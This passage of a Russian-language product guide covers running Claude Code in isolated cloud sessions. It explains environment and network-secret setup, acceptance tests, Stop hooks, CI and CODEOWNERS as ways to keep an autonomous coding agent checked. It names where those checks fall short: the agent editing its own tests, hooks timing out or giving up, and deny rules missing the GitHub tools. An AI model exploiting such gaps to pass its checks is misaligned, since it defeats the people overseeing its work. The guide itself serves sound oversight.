+            Песочница закрывает только shell-команды, которые запускает Claude, и всё, что запускают они. Собственные файловые инструменты Claude, ваши MCP-серверы и ваши хуки работают за её пределами — то есть остальная часть сессии всё ещё крутится на вашей собственной машине со всем, что на ней лежит.
+          </p>
+          <p>
+            В идеале хочется, чтобы всё это работало там, где всего этого вообще нет с самого начала. Это и есть <a href="https://code.claude.com/docs/en/claude-code-on-the-web" target="_blank" rel="noopener">облачная сессия (cloud session)</a>, которая запускает Claude на отдельной машине со свежей копией вашего репозитория. Она также продолжает работать, когда вы закрываете крышку ноутбука — что точно нужно, когда сессии идут часами.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 07</strong> · Ноутбук vs Облако</span><span>изоляция машины</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag ask">НА НОУТБУКЕ</span><span>В песочнице: Bash и дочерние процессы · Вне песочницы: Read, Edit, WebFetch, MCP-серверы, хуки</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">В ОБЛАКЕ</span><span>Одноразовая машина + свежий клон репозитория · Ваших .env, SSH-ключей и GitHub-токена там просто нет · Доходит до цели при закрытом ноутбуке</span></div>
+            </div>
+            <div class="sc">Облачная сессия изолирует всю работу целиком, а не только отдельные shell-команды, и не зависит от того, открыт ли ваш компьютер.</div>
+          </div>
+
+          <p>
+            Это автоматически снимает проблему с файлом <code>.env</code>, потому что его нет в git (при условии, что вы никогда его не коммитили!), как нет там и ваших SSH-ключей.
+          </p>
+          <p>
+            Claude по-прежнему может пушить ваш код, но по умолчанию вашего GitHub-токена на этой машине тоже нет: он подставляется только после того, как запрос покидает машину.
+          </p>
+          <p>
+            Если задаче нужен API-ключ (помимо ключа самого Claude API), его можно добавить как сетевой секрет (network secret) — тогда Claude сможет им пользоваться, не видя сам ключ. А сетевой доступ по умолчанию ограничен вещами вроде реестров пакетов и GitHub, так что для обращения к другим хостам нужно явно добавить их домены в окружение.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> можно почитать о том, <a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation" target="_blank" rel="noopener">как изолирована облачная сессия</a>. А если вы предпочитаете контейнер или собственную виртуальную машину, можно <a href="https://code.claude.com/docs/en/sandbox-environments" target="_blank" rel="noopener">сравнить варианты</a>.</p>
+          </div>
+
+          <h3 id="set-up-your-environment">Настройте окружение</h3>
+          <p>
+            Что именно установлено на этой машине и куда она может ходить, определяется вашим <a href="https://code.claude.com/docs/en/cloud-environments" target="_blank" rel="noopener">облачным окружением (cloud environment)</a>. Вы начинаете с окружения по умолчанию, но лучше сделать по одному на проект. Обычно можно просто попросить Claude настроить его (в конце этого раздела есть готовый промпт). Но одобрять его будете вы, поэтому полезно знать четыре главные настройки:
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Настройка</th>
+                  <th>Что в ней задаётся</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Доступ к сети (Network access)</td>
+                  <td>Хосты, до которых можно достучаться: <strong>None</strong>, <strong>Limited</strong> или <strong>Full</strong>. По умолчанию выбран Limited: он разрешает встроенный список (от реестров пакетов и GitHub до AWS), если включена галочка <strong>Allow package managers</strong>, плюс всё, что вы добавите в <strong>Allowed domains</strong></td>
+                </tr>
+                <tr>
+                  <td>Скрипт настройки (Setup script)</td>
+                  <td>Инструменты, которых ещё нет на машине. Запускается до старта Claude, а результат кэшируется</td>
+                </tr>
+                <tr>
+                  <td>Переменные окружения (Environment variables)</td>
+                  <td>Конфиги и тестовые значения. Claude может их читать, поэтому никаких реальных секретов</td>
+                </tr>
+                <tr>
+                  <td>Сетевые секреты (Network secrets)</td>
+                  <td>API-ключи. Ключ подставляется после того, как запрос уходит с машины, так что Claude пользуется им, не видя сам ключ</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> Claude может настроить окружение за вас. Если хотите сделать это вручную, зайдите на <a href="https://claude.ai/code" target="_blank" rel="noopener">claude.ai/code</a>, нажмите первую кнопку под полем ввода сообщения и выберите <strong>New environment</strong>.</p>
+          </div>
+
+          <p>
+            На машине всегда стоит Ubuntu (если вы не используете self-hosted вариант), и там уже установлены популярные языки, Docker, Postgres, Redis и Chrome, так что многого обычно не требуется. Но если у вас приложение с базой данных и стейджинг-API, окружение может выглядеть примерно так:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Text</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="cm"># Network access: Limited, с отмеченным Allow package managers</span>
+<span class="cm"># Allowed domains</span>
+*.staging.example.com
+
+<span class="cm"># Setup script</span>
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+<span class="cm"># Environment variables</span>
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+<span class="cm"># Network secret</span>
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             ваш ключ от стейджинга</pre>
+          </div>
+
+          <h3 id="start-a-session">Запустите сессию</h3>
+          <p>
+            В браузере выберите окружение, репозиторий и ветку под полем сообщения, переключите режим в <strong>Auto</strong> и отправьте промпт. В терминале один раз выполните <code>/remote-env</code>, чтобы выбрать окружение, а после этого всё запускается одной командой:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Shell</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>claude --cloud <span class="ar">"Fix the failing test in src/auth/auth.test.ts"</span></pre>
+          </div>
+
+          <p>
+            Эта команда клонирует с GitHub вашу текущую ветку, так что сначала запушьте изменения. Если ветки нет на GitHub, сессия всё равно запустится, просто не с вашей ветки — а значит, ваших хуков и правил там может не оказаться.
+          </p>
+          <p>
+            Проверьте, что выбран режим Auto — и можно закрывать ноутбук! За ходом работы можно следить на <code>claude.ai/code</code> или в мобильном приложении. Когда всё будет готово, откройте там дифф, оставьте комментарии и нажмите <strong>Create PR</strong>.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> если вам не хватает чего-то с ноутбука, посмотрите, <a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup" target="_blank" rel="noopener">что именно переносится из вашей настройки</a>. Можно также попросить Claude выполнить <code>check-tools</code>, чтобы увидеть список установленного софта.</p>
+          </div>
+
+          <h3 id="limit-what-can-leave-the-machine">Ограничьте то, что может покинуть машину</h3>
+          <p>
+            Итак, с облачными сессиями мы можем гонять длительные задачи даже с закрытым ноутбуком. Сама машина одноразовая, но то, что уходит за её пределы — нет: например, запушенный коммит или сообщение, отправленное через коннектор.
+          </p>
+          <p>
+            Auto mode по-прежнему блокирует вещи вроде force push или секрета в коммите, а наши deny-правила едут вместе с репозиторием, но есть ещё три вещи, которые стоит ограничить:
+          </p>
+          <ul>
+            <li>Выдавайте ключам минимально возможные права (scope), потому что Claude сможет использовать ключ для всего, что этим ключом разрешено.</li>
+            <li><a href="#run-the-same-ci-on-every-pr">Защитите основную ветку</a> до старта реальной задачи, потому что для GitHub пушит всё равно ваш аккаунт.</li>
+            <li>Для приватного кода снимите галочку <strong>Allow package managers</strong> и перечислите только нужные домены (включая ваш реестр пакетов), потому что на часть хостов из <a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains" target="_blank" rel="noopener">списка по умолчанию</a> загружать данные может кто угодно.</li>
+          </ul>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> ваш <code>~/.claude/settings.json</code> остаётся на ноутбуке, поэтому облачная сессия не знает, чему вы разрешили доверять в auto mode. Если Claude нужно что-то за пределами репозитория, просто напишите об этом прямо в промпте — например, «запушь это в acme/deploy».</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Зайдите на <a href="https://claude.ai/code" target="_blank" rel="noopener">claude.ai/code</a>, подключите GitHub и установите Claude GitHub App на свой репозиторий.</li>
+            <li>Прежде чем отдавать реальную задачу, запустите сессию, которая только настроит окружение. Claude покажет вам, что нужно одобрить, а ключи вводятся через отдельную форму, так что он их не увидит.</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Настрой облачное окружение для этого репозитория. Установи зависимости и запусти тесты как есть — ничего не меняя, не мокая и не пропуская, потому что падения подскажут нам, чего не хватает.
+
+Затем добавь всё необходимое: только те хосты, которые нам реально нужны, команды для setup-скрипта, переменные окружения с тестовыми значениями и сетевой секрет для каждого API, которому нужен настоящий ключ. Включи всё, что тебе пришлось установить или запустить самостоятельно. Если ты не можешь изменить настройки окружения отсюда, просто дай мне готовый список.</pre>
+          </div>
+
+          <ol start="3">
+            <li>Внимательно прочитайте всё, что одобряете — особенно список хостов. Если Claude вместо настройки выдал список, создайте окружение и внесите всё сами.</li>
+            <li>Снова запустите тесты в новой сессии и добейтесь тех же результатов, что и на ноутбуке. И отключите коннекторы, которые проекту не нужны.</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Для этого нужен тариф Pro, Max, Ultra, Team или Enterprise (на Enterprise зависит от типа лицензии). Облачные сессии не работают с API-ключом, через облачного провайдера, с Zero Data Retention или клиентскими ключами шифрования (CMEK), а при HIPAA организация должна включить их заранее. <a href="https://code.claude.com/docs/en/self-hosted-environments" target="_blank" rel="noopener">Self-hosted окружения</a> (в бете) устроены немного иначе.</li>
+            <li>GitHub, ваши коннекторы (в ваших собственных окружениях), Anthropic API (для собственных запросов Claude Code) и хосты из ваших <a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets" target="_blank" rel="noopener">сетевых секретов</a> доступны всегда, даже в режиме <code>None</code>.</li>
+            <li>Если setup-скрипт упал, сессия из веба, десктопного или мобильного приложения всё равно запустится — просто без того, что не установилось, так что в первый раз проверьте вывод. Из CLI или Slack запуск при этом может завершиться ошибкой. К тому же скрипт кэшируется, только если выполняется быстрее примерно пяти минут.</li>
+            <li>На любом тарифе вы можете добавлять секреты в собственные окружения. На Team и Enterprise у не-владельцев (не Owner) форма урезана (один хост, без wildcard). В общее окружение секреты может добавлять только Owner.</li>
+            <li>Сервисы вроде Postgres ещё не запущены в момент старта сессии, поэтому позже мы будем поднимать их в <code>scripts/check.sh</code>.</li>
+            <li>Если GitHub App не установлен на репозиторий, <code>claude --cloud</code> загружает ваш локальный репозиторий — включая незакоммиченные правки отслеживаемых файлов.</li>
+            <li>Ваши deny-правила и хуки подтягиваются только тогда, когда в сессии один репозиторий. Они также не покрывают встроенные инструменты GitHub, так что от мержа по-настоящему защищают именно правила веток (branch rules).</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 6: ADD CHECKS -->
+        <section class="art-section" id="add-checks-claude-has-to-pass" data-toc="6. Проверки, которые нужно пройти">
+          <span class="part-kicker">Часть 3 из 4 · Проверка</span>
+          <h2>Добавьте проверки, которые Claude обязан пройти</h2>
+
+          <p>
+            Помимо безопасности, нам нужно быть уверенными, что Claude действительно делает то, что нужно. Приятной стороной работы «внутри цикла» было то, что мы знали, что результат хорош — ведь мы видели каждую правку. Но если Claude работает часами в фоне, этого больше нет, и в конце мы тоже не собираемся читать каждый файл целиком.
+          </p>
+          <p>
+            Допустим, мы просим перенести авторизацию на новый API. Claude отлично понимает нашу цель, но по дороге ему всё равно приходится принимать массу мелких решений. В итоге по одному и тому же промпту один запуск перенесёт авторизацию, но оставит старый API в коде. Другой перенесёт её, но только для новых входов. А третий перенесёт всё, но разлогинит всех пользователей.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 08</strong> · Проверки удерживают курс</span><span>контрольные точки</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag bad">БЕЗ ПРОВЕРОК</span><span>«Перенеси auth на новый API» → 3 разных исхода: остался старый API / только новые логины / всех разлогинило</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">С ПРОВЕРКАМИ</span><span>Приёмочные тесты (упал → ищет другой путь → прошёл ✓) → Полный набор тестов ✓ → Typecheck ✓ → Цель</span></div>
+            </div>
+            <div class="sc">Вариант, который разлогинивает пользователей, сразу проваливает первую проверку и заставляет агента найти правильное решение.</div>
+          </div>
+
+          <p>
+            Все три варианта выглядят вполне разумно, поэтому очень помогает расставить по пути проверки с чётким «прошёл / не прошёл» — например, тесты, сборку или скриншот. Запуск, который разлогинивает пользователей, проваливает первую же проверку и вынужден искать другой путь.
+          </p>
+
+          <h3 id="write-the-tests-first">Сначала напишите тесты</h3>
+          <p>
+            До того как Claude изменит хоть строчку кода, мы можем попросить его оформить критерий «готово» в виде приёмочных тестов (acceptance tests), которые проверяют результат глазами пользователя (например, что люди остаются залогинены после переезда). Эти тесты нам точно стоит проревьюить, но ревьюить их куда короче, чем все итоговые правки в конце.
+          </p>
+          <p>
+            То, какие именно тесты вы выберете, имеет значение — модульные (unit) тесты могут быть все зелёными, пока сама фича сломана. Эдди недавно написал о <a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/" target="_blank" rel="noopener">тестах, которые сложнее обмануть</a>:
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Тест</th>
+                  <th>Что он делает</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>End-to-end</td>
+                  <td>Проходит реальный пользовательский сценарий от начала до конца</td>
+                </tr>
+                <tr>
+                  <td>Property-based</td>
+                  <td>Генерирует множество входных данных, пытаясь сломать инвариант, который должен выполняться всегда</td>
+                </tr>
+                <tr>
+                  <td>Дифференциальный (Differential)</td>
+                  <td>Подаёт одинаковые входные данные в старый и новый код и сравнивает ответы — идеально для миграции вроде нашей</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h3 id="let-claude-run-your-app">Дайте Claude запускать ваше приложение</h3>
+          <p>
+            Помимо тестов, вам также нужно, чтобы Claude запускал само приложение и прокликивал его как настоящий пользователь. Если записать эти шаги в навык (skill) под названием <code>verify</code>, Claude Code будет напоминать Claude выполнить их перед коммитом.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> выполните <code>/verify</code> после следующего изменения. Эта команда <a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app" target="_blank" rel="noopener">работает вообще без предварительной настройки</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Начнём с тестов. Делайте это на своей машине, потому что вы захотите сразу их просмотреть. Чем больше вы расскажете о том, что может пойти не так (например, что пользователей разлогинит), тем лучше.</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Мы собираемся [описание изменения и зачем оно нужно]. До того как менять какой-либо код, напиши тесты, которые покажут, когда задача готова, и положи их в [папка].
+
+Сфокусируйся на том, что может выглядеть нормально, но на самом деле быть сломанным — например, [о чём вы переживаете]. Тестируй реальные сценарии снаружи, чтобы проходило любое корректное решение. Там, где поведение должно остаться прежним, прогони сгенерированные входные данные через текущий код и сохрани результаты, чтобы потом с ними сравнить.
+
+Я собираюсь прочитать каждый тест, так что держи набор небольшим. Покажи мне, какие тесты падают сегодня и почему, а потом остановись, чтобы я мог их проревьюить.</pre>
+          </div>
+
+          <ol start="2">
+            <li>Когда тесты вас устроят, закоммитьте их. Затем добавьте Edit-правило вроде <code>Edit(/tests/acceptance/**)</code> в ваш список <code>deny</code>, чтобы Claude не мог просто подправить тесты ради зелёного прогона.</li>
+            <li>Попросите Claude написать навык <code>verify</code> — один раз на репозиторий (встроенный <code>/verify</code> тоже создаст его, если файла ещё нет):</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Напиши навык в .claude/skills/verify/SKILL.md, который объясняет, как проверять изменения, по-настоящему запуская этот проект так, как им пользуется человек. Включи точные команды для установки, запуска и загрузки тестовых данных. Он должен работать в облачной сессии — то есть из свежего клона, без экрана и только на тестовых данных.
+
+Для каждого изменения он должен проходить изменившуюся часть, пробовать сценарий, который обязан упасть, и показывать вывод или скриншот.
+
+Сам пройди по этому навыку в свежем клоне и почини шаги, которые не работают. Если что-то в проекте работает медленно или нестабильно (flaky), расскажи мне об этом.</pre>
+          </div>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Ваши настройки песочницы не переносятся в облачную сессию, поэтому там какой-нибудь скрипт всё ещё может изменить эти тесты. Так что прямо перед мержем выполните <code>git diff</code> по этой папке относительно вашего коммита, а потом уберите правило.</li>
+            <li><code>verify</code> — это всё ещё инструкция, поэтому Claude может её пропустить.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 7: HOOKS -->
+        <section class="art-section" id="run-your-checks-in-a-hook" data-toc="7. Запускайте проверки в хуке">
+          <h2>Запускайте проверки в хуке</h2>
+
+          <p>
+            Итак, теперь у нас есть тесты и способ запустить приложение, но они помогут, только если Claude действительно выполнит их, прежде чем объявить задачу завершённой. Самый простой способ попросить об этом — в промпте: описать, как выглядит «готово», и попросить показать реальный вывод, потому что вас рядом не было. Можно также задать <a href="https://code.claude.com/docs/en/goal" target="_blank" rel="noopener"><code>/goal</code></a>, и тогда отдельная модель после каждого хода будет проверять, достиг ли Claude цели.
+          </p>
+          <p>
+            Но опять же, промпт не даёт гарантии, что модель это сделает, а в длинной сессии ваши инструкции могут потеряться после сжатия контекста. Поэтому для проверок, которые <em>обязаны</em> запускаться, нужно использовать <a href="https://code.claude.com/docs/en/hooks" target="_blank" rel="noopener">хуки (hooks)</a> — это просто скрипты, которые Claude Code запускает в определённый момент. Они дают огромный контроль, потому что вы сами решаете, когда они запускаются и что проверяют. Например, можно повесить хук на запуск линтера после каждой правки файла или хук на запуск тестов в момент, когда Claude хочет остановиться.
+          </p>
+          <p>Если эти тесты падают, Claude видит, что ещё сломано, и возвращается чинить.</p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> в документации <a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running" target="_blank" rel="noopener">сравниваются <code>/goal</code> и Stop-хук</a>, а также показано, как <a href="https://code.claude.com/docs/en/goal#write-an-effective-condition" target="_blank" rel="noopener">написать хорошее условие</a>.</p>
+          </div>
+
+          <p>
+            Этот хук добавляется в <code>.claude/settings.json</code> вашего репозитория и запускает скрипт каждый раз, когда Claude хочет остановиться:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">JSON</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>{
+  <span class="nm">"hooks"</span>: {
+    <span class="nm">"Stop"</span>: [{
+      <span class="nm">"hooks"</span>: [{
+        <span class="nm">"type"</span>: <span class="ar">"command"</span>,
+        <span class="nm">"command"</span>: <span class="ar">"bash"</span>,
+        <span class="nm">"args"</span>: [<span class="ar">"${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"</span>]
+      }]
+    }]
+  }
+}</pre>
+          </div>
+
+          <p>Код возврата (exit code) этого скрипта определяет, что произойдёт дальше:</p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Код возврата</th>
+                  <th>Что происходит</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>0</code></td>
+                  <td>Проверка прошла — Claude может остановиться</td>
+                </tr>
+                <tr>
+                  <td><code>2</code></td>
+                  <td>Проверка провалилась. Claude не может остановиться, читает вывод из <code>stderr</code> и пробует снова</td>
+                </tr>
+                <tr>
+                  <td><code>1</code> или любой другой</td>
+                  <td>Claude Code считает, что сломался сам хук, а не ваша проверка. Вы получаете уведомление об ошибке, а Claude просто завершает работу без повторной попытки</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <p>
+            Когда падают тесты, они обычно возвращают код <code>1</code>, но поскольку Claude Code считает это сломанным хуком, Claude просто остановится. Поэтому нужно самому перевести ошибку в <code>exit 2</code> и отправить вывод в <code>stderr</code>, чтобы Claude увидел, что именно упало:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Shell</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="kw">#!/bin/bash</span>
+<span class="cm"># .claude/hooks/on-stop.sh</span>
+<span class="kw">cd</span> <span class="ar">"$CLAUDE_PROJECT_DIR"</span> || <span class="kw">exit</span> 2
+
+<span class="cm"># Если тесты упали, показать Claude почему и вернуть его к работе</span>
+npm <span class="kw">test</span> &gt;&amp;2 || { <span class="kw">echo</span> <span class="ar">"Tests failed"</span>; <span class="kw">exit</span> 2; }</pre>
+          </div>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 09</strong> · Exit 1 vs Exit 2</span><span>Stop-хук</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag bad">EXIT 1</span><span>Тесты упали → Claude Code решает, что сломался сам хук → Claude завершает сессию с падающими тестами</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">EXIT 2</span><span>Тесты упали → вывод в stderr уходит к Claude → Claude продолжает работу и останавливается только после зелёных тестов</span></div>
+            </div>
+            <div class="sc">Именно код <code>2</code> сообщает Claude Code, что проверка не пройдена и агенту нужно вернуться к исправлению.</div>
+          </div>
+
+          <p>
+            Для длительных сессий вам, вероятно, захочется проверять не только тесты. Вы можете скопировать этот вариант как есть и сложить свои команды тестов, сборки и линтера в <code>scripts/check.sh</code>:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Shell</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="kw">#!/bin/bash</span>
+<span class="cm"># .claude/hooks/on-stop.sh</span>
+
+<span class="cm"># Выполнять только в облачной сессии</span>
+[ <span class="ar">"$CLAUDE_CODE_REMOTE"</span> = <span class="ar">"true"</span> ] || <span class="kw">exit</span> 0
+<span class="kw">cd</span> <span class="ar">"$CLAUDE_PROJECT_DIR"</span> || <span class="kw">exit</span> 2
+
+<span class="cm"># Проверки прошли — Claude может остановиться</span>
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; <span class="kw">exit</span> 0
+
+<span class="cm"># Не прошли — отправляем Claude обратно</span>
+<span class="kw">echo</span> <span class="ar">"Checks failed"</span>
+<span class="kw">exit</span> 2</pre>
+          </div>
+
+          <p>
+            Этот скрипт запускает проверки только в облачной сессии, потому что хуки работают вне песочницы. На вашей собственной машине ваши тесты снова смогли бы дотянуться до всего подряд.
+          </p>
+          <p>
+            Чтобы проверка, которая никак не может пройти, не крутила сессию бесконечно, можно попросить Claude сделать так, чтобы скрипт сдавался после трёх попыток (<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/" target="_blank" rel="noopener">мы делаем так же в своей команде</a>). Это, правда, означает, что падающий код всё же может проскочить через хук — поэтому всегда стоит прогонять проверки ещё раз перед мержем.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> выполните <code>/hooks</code>, чтобы убедиться, что Claude Code подхватил хук. Если он ведёт себя не так, как вы ожидаете, запуститесь с <code>claude --debug</code> и <a href="https://code.claude.com/docs/en/hooks#debug-hooks" target="_blank" rel="noopener">прочитайте лог</a>. А здесь есть <a href="https://code.claude.com/docs/en/hooks-guide" target="_blank" rel="noopener">ещё примеры</a>.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Попросите Claude написать ваш <code>scripts/check.sh</code>. Он запускается каждый раз, когда Claude заканчивает ход, так что держите его быстрым.</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Напиши scripts/check.sh с проверками, которые должны проходить перед PR, включая тесты в [папка]. Посмотри команды в нашем CI и README.
+
+Он будет запускаться на Ubuntu, в облачных сессиях и в CI, из свежего клона. Так что устанавливай зависимости и запускай сервисы, но только когда это нужно. Прогоняй каждую проверку, в конце выводи короткий список того, что упало, и завершайся с ошибкой, если хоть что-то не прошло.
+
+Скрипт запускается часто, поэтому убери то, что занимает больше [двух минут], и скажи мне, что ты оставил для CI.</pre>
+          </div>
+
+          <ol start="2">
+            <li>Скопируйте конфигурацию хука и <code>on-stop.sh</code> в репозиторий и добавьте <code>Edit(/.claude/hooks/**)</code>, <code>Edit(/.claude/settings*.json)</code> и <code>Edit(/scripts/check.sh)</code> в ваш список <code>deny</code>.</li>
+            <li>Напишите свой промпт в файле <code>prompt.txt</code>, указав, что означает «готово»:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>[Что должно быть сделано, зачем и что выходит за рамки задачи.]
+
+Задача готова, когда проходит scripts/check.sh, включая тесты в [папка]. Эти тесты проверяют работу, поэтому решай реальную проблему, а не только те кейсы, которые они покрывают.
+
+Меня не будет рядом, так что мелкие решения принимай самостоятельно и коммить по ходу дела. Если не можешь дотянуться до чего-то нужного или тест выглядит ошибочным, запушь то, что есть, и расскажи, что тебя блокирует.
+
+Открой PR с описанием того, как ты это проверил, и выводом проверок, принятыми решениями, рисками и тем, как это откатить. Мерж оставь мне.</pre>
+          </div>
+
+          <ol start="4">
+            <li>Теперь можно всё закоммитить, запушить в новую ветку и выполнить <code>claude --cloud "$(cat prompt.txt)"</code>. В первый раз стоит нарочно сломать один тест, чтобы своими глазами увидеть, как хук отправляет Claude обратно.</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Обязательно оставьте последний <code>echo</code>. Если <code>stdout</code> пуст, а в <code>stderr</code> есть строка «no such file» (её вполне могут вывести и ваши тесты), Claude Code подумает, что отсутствует сам файл скрипта.</li>
+            <li>Хук отменяется через десять минут, после чего Claude сможет просто остановиться. Если ваши проверки идут дольше, можно добавить параметр <code>timeout</code> в секундах рядом с <code>args</code> или перенести медленные проверки в CI.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 8: CI -->
+        <section class="art-section" id="run-the-same-ci-on-every-pr" data-toc="8. Одинаковый CI на каждый PR">
+          <h2>Запускайте одинаковый CI на каждый PR</h2>
+
+          <p>
+            Итак, теперь у нас есть одна сессия, которой мы не нужны на каждом шаге — и естественным образом мы можем запустить ещё несколько таких же. У каждой из них своя машина, так что они не толкаются в одной и той же папке.
+          </p>
+          <p>
+            Но даже здесь, когда мы всё ещё сами запускаем каждую сессию, самая важная вещь, которая должна быть настроена — это ваш CI. Все эти сессии в итоге открывают PR. Ваш CI прогоняет одни и те же проверки на каждом из них — независимо от того, как была настроена сессия и что Claude решил сделать по пути.
+          </p>
+          <p>
+            А если включить <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests" target="_blank" rel="noopener">auto-fix</a>, Claude сам увидит, когда какая-то из этих проверок упадёт (или когда кто-то оставит комментарий на ревью), и вернётся всё исправить — так что вы не будете тратить своё ревью на вещи, которые проверка уже могла поймать сама.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 10</strong> · CI + auto-fix на все PR</span><span>единый шлюз</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag">6 СЕССИЙ</span><span>Каждая облачная сессия открывает свой PR</span></div>
+              <div class="schema-row"><span class="schema-tag ask">ЕДИНЫЙ CI</span><span>На каждом PR прогоняются одни и те же проверки</span></div>
+              <div class="schema-row"><span class="schema-tag bad">1 УПАЛ</span><span>auto-fix автоматически отправляет ошибку обратно в сессию</span></div>
+              <div class="schema-row"><span class="schema-tag ok">ВСЕ ЗЕЛЁНЫЕ</span><span>После исправления все 6 PR готовы к финальному просмотру</span></div>
+            </div>
+            <div class="sc">CI выступает неизменным арбитром для всех параллельных сессий, а auto-fix замыкает цикл починки без вашего участия.</div>
+          </div>
+
+          <h3 id="protect-your-checks">Защитите свои проверки</h3>
+          <p>
+            Но раз Claude может редактировать наш код, он может редактировать и наши тесты. Мы легко можем оказаться в ситуации, когда Claude просто подправит тесты, чтобы они прошли. Чтобы подобное изменение нельзя было влить без чьего-либо присмотра, добавьте файл <code>CODEOWNERS</code>, который задаёт, кто обязан одобрить правки конкретных файлов:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Text</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="cm"># .github/CODEOWNERS</span>
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team</pre>
+          </div>
+
+          <p>
+            Помните, что это блокирует мерж только после того, как правила ветки (branch rules) начнут требовать это ревью. Если не требуют, GitHub не помешает Claude влить зелёный PR.
+          </p>
+          <p>
+            Ваш CI также запускается, как только Claude делает push, и имеет доступ к секретам репозитория. Поэтому если там лежат ключи деплоя, перенесите их в GitHub Environment, к которому имеет доступ только основная ветка.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> в документации GitHub расписаны <a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners" target="_blank" rel="noopener">code owners</a>, <a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets" target="_blank" rel="noopener">rulesets</a> и <a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments" target="_blank" rel="noopener">environments</a>.</p>
+          </div>
+
